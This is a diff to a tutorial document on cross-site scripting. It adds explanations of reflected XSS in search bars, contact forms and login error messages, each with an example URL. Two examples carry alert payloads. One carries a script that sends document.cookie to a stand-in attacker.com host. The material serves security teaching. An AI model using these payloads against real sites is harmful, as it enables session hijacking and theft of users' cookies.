@@ -2,14 +2,34 @@
 
 To start to get familiar with simple XSS methods, do the first 2 levels of the game.
 
-* Level 1 covers **[Reflective XSS](https://portswigger.net/web-security/cross-site-scripting/reflected)**
+### Level 1 covers **[Reflective XSS](https://portswigger.net/web-security/cross-site-scripting/reflected)**
 
 Reflective XSS occurs when an attacker injects malicious scripts into input fields/URLs. The request is the reflected back to the attacker by the web application. This most commonly happens when user-supplied data is not properly validated before it is echoed back to the user. 
 
 * **Search Bar** 
-   * A search bar can reflect the user's query back in the search results without proper input validation. An attack 
+   * A search bar can reflect the user's query back in the search results without proper input validation. An attacker could craft a malicious URL containing a script. 
+   * If the website reflects the query directly onto the search results page without sanitization, the script will be executed when the page loads, showing an alert box with the message `XSS`. 
 
-* Level 2 covers **[Stored XSS](https://portswigger.net/web-security/cross-site-scripting/stored)**
+````
+https://vulnerable-website.com/search?q=<script>alert('XSS');</script>
+````
+
+* **Contact Form** 
+   * A website may have a conduct form where users can input their name, email, and message. If the website reflects the user's input back to them without proper sanitization and attacker could craft a URL with a malicious script in the message field:
+
+````
+https://vulnerable-website.com/contact?message=<script>fetch('https://attacker.com/steal-cookies.php?cookie='+document.cookie);</script>
+````
+
+* **Error Message** 
+   * Sometimes websites mat reflect user input in error messages. For instance, if a website has a login page and reflects the username in an error message when the login fails, and attacker could craft a URL with a malicious username: 
+
+````
+https://vulnerable-website.com/login?username=<script>alert('XSS');</script>&password=anything
+
+````
+
+### Level 2 covers **[Stored XSS](https://portswigger.net/web-security/cross-site-scripting/stored)**
 
 Stored XSS occurs when an attacker injects malicious scripts into a website, which is then later executed when other users interact with the affected page. 
 
